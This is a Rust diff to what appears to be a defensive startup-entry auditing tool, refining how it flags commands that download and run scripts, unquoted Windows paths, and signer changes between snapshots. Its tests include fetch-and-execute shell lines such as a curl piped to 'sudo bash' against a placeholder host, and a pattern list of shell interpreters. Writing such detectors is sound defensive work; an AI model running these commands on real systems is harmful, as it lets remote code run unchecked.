@@ -96,20 +96,28 @@ pub fn flags(e: &Entry) -> Vec<String> {
         out.push("contains a web address".into());
     }
     let fetch = cmd.contains("curl ") || cmd.contains("wget ");
-    let piped_to_shell = cmd.split('|').skip(1).any(|part| {
-        let word = part.split_whitespace().next().unwrap_or("");
-        let word = word.rsplit('/').next().unwrap_or(word);
+    let shell_word = |w: &str| {
+        let w = w.rsplit('/').next().unwrap_or(w);
         matches!(
-            word,
+            w,
             "sh" | "bash" | "dash" | "zsh" | "ksh" | "python" | "python3" | "perl"
         )
+    };
+    // `curl x | sh`, `curl x | sudo bash`, but not `curl x || sh y` or `curl x | sha256sum`.
+    let piped_to_shell = cmd.replace("||", ";").split('|').skip(1).any(|part| {
+        part.split_whitespace()
+            .find(|w| !matches!(*w, "sudo" | "env" | "-e") && !w.contains('='))
+            .is_some_and(shell_word)
     });
-    if fetch && piped_to_shell {
+    let process_substitution = cmd.contains("<(curl") || cmd.contains("<(wget");
+    if (fetch && piped_to_shell) || process_substitution {
         out.push("downloads and runs a script".into());
     }
     // An unquoted path with spaces: Windows tries each part up to a space first, so a
     // program planted at C:\Program.exe would run instead (a known way to gain rights).
+    // Drivers are loaded by the kernel from the exact path, so spaces do not matter there.
     if windows_style
+        && e.kind != Kind::Driver
         && machine_wide(e)
         && !e.command.trim_start().starts_with('"')
         && e.file.as_ref().is_some_and(|f| {
@@ -134,9 +142,27 @@ fn encoded_switch(word: &str) -> bool {
 }
 
 /// Hidden folders in home folders that tools commonly install programs into.
-const USUAL_HIDDEN: [&str; 16] = [
-    ".local", ".cargo", ".config", ".npm", ".nvm", ".pyenv", ".rbenv", ".steam", ".var", ".dotnet",
-    ".bun", ".deno", ".volta", ".sdkman", ".asdf", ".rustup",
+const USUAL_HIDDEN: [&str; 20] = [
+    ".local",
+    ".cargo",
+    ".config",
+    ".npm",
+    ".nvm",
+    ".pyenv",
+    ".rbenv",
+    ".steam",
+    ".var",
+    ".dotnet",
+    ".bun",
+    ".deno",
+    ".volta",
+    ".sdkman",
+    ".asdf",
+    ".rustup",
+    ".dropbox-dist",
+    ".nix-profile",
+    ".vscode",
+    ".vscode-server",
 ];
 
 fn file_flags(e: &Entry, f: &FileInfo, windows_style: bool, out: &mut Vec<String>) {
@@ -288,6 +314,25 @@ fn signer(f: Option<&FileInfo>) -> String {
     }
 }
 
+/// The same signer, whether found in the file or in a catalog (Windows moves files
+/// between the two in updates).
+fn same_signature(a: &Signature, b: &Signature) -> bool {
+    match (a, b) {
+        (Signature::Signed { by: x, .. }, Signature::Signed { by: y, .. }) => x == y,
+        _ => a == b,
+    }
+}
+
+/// The program's own name is the same, or one of the two runs could not read it (such as a
+/// baseline saved by an older version): only a name that is there both times and differs
+/// counts as a swap.
+fn same_original_name(a: Option<&str>, b: Option<&str>) -> bool {
+    match (a, b) {
+        (Some(x), Some(y)) => x.eq_ignore_ascii_case(y),
+        _ => true,
+    }
+}
+
 /// Windows paths ignore case, Linux paths do not.
 fn same_path(a: &str, b: &str) -> bool {
     if a.starts_with('/') {
@@ -343,7 +388,7 @@ fn compare(old: &Entry, new: &Entry) -> Option<(ChangeKind, Vec<String>)> {
                     y & 0o7777
                 ));
             }
-            if a.signature != b.signature
+            if !same_signature(&a.signature, &b.signature)
                 && a.signature != Signature::NotChecked
                 && b.signature != Signature::NotChecked
             {
@@ -368,14 +413,14 @@ fn compare(old: &Entry, new: &Entry) -> Option<(ChangeKind, Vec<String>)> {
         (of, nf),
         (Some(a), Some(b)) if matches!((&a.signature, &b.signature),
             (Signature::Signed { by: x, .. }, Signature::Signed { by: y, .. }) if x == y && x != "unknown signer")
-            && a.original_name.as_deref().map(str::to_lowercase) == b.original_name.as_deref().map(str::to_lowercase)
+            && same_original_name(a.original_name.as_deref(), b.original_name.as_deref())
     );
     if file_only
         && !signed_same
         && let (Some(a), Some(b)) = (of, nf)
         && a.original_name.is_some()
         && b.original_name.is_some()
-        && a.original_name != b.original_name
+        && !same_original_name(a.original_name.as_deref(), b.original_name.as_deref())
     {
         what.push(format!(
             "now a different program: {} (was {})",
@@ -942,6 +987,55 @@ mod tests {
         assert_eq!(
             diff(&snap(vec![a]), &snap(vec![b])).changes[0].change,
             ChangeKind::Changed
+        );
+    }
+
+    #[test]
+    fn catalog_moves_and_unknown_original_names_are_still_updates() {
+        let mut fa = file(
+            r"C:\a.exe",
+            "1",
+            Signature::Signed {
+                by: "Vendor".into(),
+                catalog: false,
+            },
+        );
+        fa.original_name = None; // a baseline from before original names were recorded
+        let a = entry(Kind::Run, RUN, "A", r"C:\a.exe", Some(fa));
+        let mut fb = file(
+            r"C:\a.exe",
+            "2",
+            Signature::Signed {
+                by: "Vendor".into(),
+                catalog: true,
+            },
+        );
+        fb.original_name = Some("A.EXE".into());
+        let mut b = a.clone();
+        b.file = Some(fb);
+        let d = diff(&snap(vec![a]), &snap(vec![b]));
+        assert_eq!(
+            d.changes[0].change,
+            ChangeKind::Updated,
+            "{:?}",
+            d.changes[0].what
+        );
+    }
+
+    #[test]
+    fn shell_lines_that_fetch() {
+        let f = |c: &str| flags(&entry(Kind::Cron, "/etc/crontab", "x", c, None));
+        assert!(
+            f("curl -s http://x.invalid/a | sudo bash")
+                .contains(&"downloads and runs a script".to_string())
+        );
+        assert!(
+            f("bash <(curl -s http://x.invalid/a)")
+                .contains(&"downloads and runs a script".to_string())
+        );
+        assert!(
+            !f("curl -s http://x.invalid/a || sh /opt/fallback.sh")
+                .contains(&"downloads and runs a script".to_string())
         );
     }
 
